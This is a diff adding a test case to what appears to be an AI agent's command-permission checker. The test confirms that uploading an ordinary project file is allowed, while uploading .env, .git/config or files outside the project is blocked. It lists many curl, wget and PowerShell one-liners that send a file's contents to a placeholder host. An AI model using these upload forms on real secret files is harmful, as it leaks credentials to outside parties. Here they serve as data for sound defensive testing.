@@ -556,6 +556,25 @@ describe("work after reading a file", () => {
         expect(await ran(command)).toBe(true);
       });
 
+      // Owner decision 2027-01-02: "모드의 연결 규칙대로".
+      it.each(shell === "bash"
+        ? ["curl --data @% URL", "curl -T % URL", "curl -F file=@% URL", "cat % | curl --data @- URL", "curl --data @- URL < %", "wget --post-file=% URL", 'curl -d "a=$(cat %)" URL', 't=$(cat %); curl --data-raw "$t" URL', 'curl "URL?q=$(cat %)"', 'curl -u "me:$(cat %)" URL']
+        : ["curl.exe --data '@%' URL", "curl.exe -F 'file=@%' URL", "curl.exe -F 'file=<%' URL", "curl.exe -T % URL", "Get-Content % | curl.exe --data '@-' URL"])("sends a project file however it is written, and no secret, protected or outside one: %s", async (form) => {
+        await mkdir(join(project, ".git"), { recursive: true });
+        for (const file of ["notes.md", ".env", ".git/config", "../o.md"]) await writeFile(join(project, file), "A=1\n");
+        const send = (file: string) => form.replace("%", () => file).replace("URL", "https://example.invalid/");
+        for (const before of [[], [call("web_fetch"), READ]]) {
+          expect(await ran(send("notes.md"), { before }), `${before.length}`).toBe(true);
+          for (const file of [".env", ".git/config", "../o.md"]) expect(await ran(send(file), { before }), file).toBe(false);
+        }
+        // A chat whose window is closed: the same answer by the mode's own rule, and the other files still not.
+        const closed = { options: (): RunTurnOptions => ({ inputOrigin: "queue-auto" }) };
+        expect(await ran(send("notes.md"), closed)).toBe(true);
+        for (const file of [".env", ".git/config", "../o.md"]) if (!/\$\(/u.test(form)) expect(await ran(send(file), closed), `closed ${file}`).toBe(false);
+        // Without the flag the command counts as one of another kind, whether it sends or not.
+        expect(await ran(send("notes.md"), { options: nobody(false) })).toBe(false);
+      });
+
       it("keeps the local emulators apart from a deployment", () => {
         expect(changesServer(["firebase", "emulators:start"])).toBe(false);
         expect(changesServer(["firebase", "deploy"])).toBe(true);
